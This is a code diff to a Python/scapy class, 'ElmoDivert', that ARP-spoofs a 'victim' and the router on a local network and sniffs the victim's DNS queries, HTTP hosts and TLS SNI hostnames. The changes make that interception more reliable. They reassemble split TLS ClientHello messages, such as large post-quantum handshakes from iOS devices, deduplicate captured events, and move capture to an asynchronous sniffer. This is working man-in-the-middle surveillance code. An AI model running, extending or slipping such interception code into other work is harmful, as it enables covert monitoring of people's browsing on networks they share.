@@ -3,7 +3,7 @@ import subprocess
 import threading
 import time
 
-from scapy.all import ARP, Ether, sendp, srp, IP, DNS, DNSQR, TCP, Raw, sniff, get_if_hwaddr
+from scapy.all import ARP, AsyncSniffer, Ether, sendp, srp, IP, DNS, DNSQR, TCP, Raw, get_if_hwaddr
 
 from constants import IS_LINUX, IS_WINDOWS
 from tools.utils import _find_cmd, threaded
@@ -75,6 +75,9 @@ class ElmoDivert:
         self._to_victim = None
         self._to_victim_broadcast = None
         self._to_router = None
+        self._sniffer = None
+        self._tls_buffers: dict[tuple, bytearray] = {}
+        self._recent_events: dict[tuple, float] = {}
 
     # ====================== IP FORWARDING ======================
 
@@ -304,7 +307,7 @@ class ElmoDivert:
                 break
             except Exception as e:
                 print(f"[ARP spoof error] {e}")
-            self._stop_event.wait(1.0)
+            self._stop_event.wait(0.75)
 
     def is_same_segment(self, timeout: float = 1.5) -> bool:
         """
@@ -401,6 +404,20 @@ class ElmoDivert:
                 payload = bytes(pkt[Raw].load) if pkt.haslayer(Raw) else bytes(pkt[TCP].payload)
                 if payload:
                     sni = self._extract_sni(payload)
+                    if not sni and pkt.haslayer(IP):
+                        # Reassemble multi-segment TLS ClientHello (e.g. iOS post-quantum ML-KEM > 1500B)
+                        flow_key = (pkt[IP].src, pkt[TCP].sport, pkt[IP].dst, pkt[TCP].dport)
+                        buf = self._tls_buffers.get(flow_key)
+                        if payload[0] == 0x16 and len(payload) >= 6 and payload[5] == 1:
+                            buf = bytearray(payload)
+                            self._tls_buffers[flow_key] = buf
+                        elif buf is not None:
+                            buf.extend(payload)
+                            sni = self._extract_sni(bytes(buf))
+                            if sni or len(buf) > 4096:
+                                self._tls_buffers.pop(flow_key, None)
+                        if len(self._tls_buffers) > 128:
+                            self._tls_buffers.clear()
                     if sni:
                         hostname, protocol = sni, "HTTPS"
             except Exception:
@@ -422,6 +439,15 @@ class ElmoDivert:
                 pass
 
         if hostname and self.callback:
+            # Deduplicate twin frames (incoming from victim + forwarded to router on same iface)
+            now = time.monotonic()
+            event_key = (protocol, hostname)
+            last_seen = self._recent_events.get(event_key, 0.0)
+            if now - last_seen < 1.0:
+                return
+            self._recent_events[event_key] = now
+            if len(self._recent_events) > 256:
+                self._recent_events.clear()
             print(f"[ElmoDivert] {protocol} → {hostname}")
             self.callback(hostname, protocol)
 
@@ -430,18 +456,23 @@ class ElmoDivert:
         print(f"Starting capture on {self.interface}...")
 
         try:
-            while not self._stop_event.is_set():
-                sniff(
-                    filter=filter_str,
-                    prn=self._process_packet,
-                    store=0,
-                    iface=self.interface,
-                    timeout=1,
-                    stop_filter=lambda p: self._stop_event.is_set()
-                )
+            self._sniffer = AsyncSniffer(
+                filter=filter_str,
+                prn=self._process_packet,
+                store=0,
+                iface=self.interface,
+            )
+            self._sniffer.start()
+            self._stop_event.wait()
         except Exception as e:
             print(f"Capture error: {e}")
         finally:
+            if self._sniffer is not None:
+                try:
+                    self._sniffer.stop()
+                except Exception:
+                    pass
+                self._sniffer = None
             print("Capture stopped.")
 
     def start(self):
